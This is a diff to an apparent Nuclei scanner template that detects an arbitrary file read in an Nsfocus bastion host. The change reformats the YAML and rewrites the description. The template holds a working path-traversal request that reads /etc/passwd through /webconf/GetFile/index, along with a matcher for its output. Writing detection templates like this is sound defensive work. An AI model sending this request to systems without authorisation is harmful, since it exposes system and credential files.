@@ -4,10 +4,10 @@ info:
   name: Nsfocus - Arbitrary File Read
   author: ritikchaddha
   severity: high
-  description: |
-    Nsfocus bastion has an Arbitrary File Read Vulnerability through '/webconf/GetFile/'.
+  description: |-
+    An Nsfocus device has a vulnerability that allows unauthorized access to internal files. This could expose sensitive data or system configurations. The IT team should apply vendor security updates or reconfigure the device to fix this issue.
   reference:
-    - https://forum.butian.net/article/250
+  - https://forum.butian.net/article/250
   metadata:
     max-request: 2
     verified: true
@@ -17,29 +17,29 @@ info:
 flow: http(1) && http(2)
 
 http:
-  - raw:
-      - |
-        GET /user/requireLogin HTTP/1.1
-        Host: {{Hostname}}
+- raw:
+  - |
+    GET /user/requireLogin HTTP/1.1
+    Host: {{Hostname}}
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "contains(tolower(body), 'nsfocus')"
-          - "status_code == 200"
-        condition: and
-        internal: true
+  matchers:
+  - type: dsl
+    dsl:
+    - "contains(tolower(body), 'nsfocus')"
+    - "status_code == 200"
+    condition: and
+    internal: true
 
-  - raw:
-      - |
-        GET /webconf/GetFile/index?path=../../../../../../../../../../../../../../etc/passwd HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded
+- raw:
+  - |
+    GET /webconf/GetFile/index?path=../../../../../../../../../../../../../../etc/passwd HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "regex('root:.*:0:0:', body)"
-          - "status_code == 200"
-        condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - "regex('root:.*:0:0:', body)"
+    - "status_code == 200"
+    condition: and
 # digest: 4a0a004730450220605c545ecb77feb4c5b016ac57d356a1b060bb9a19ed08028f27497a14736bd3022100a9e82d3261705203ca8be9aa8eb6fd75ec660e461ff39ef76fcc276414698abd:922c64590222798bb761d5b6d8e72950
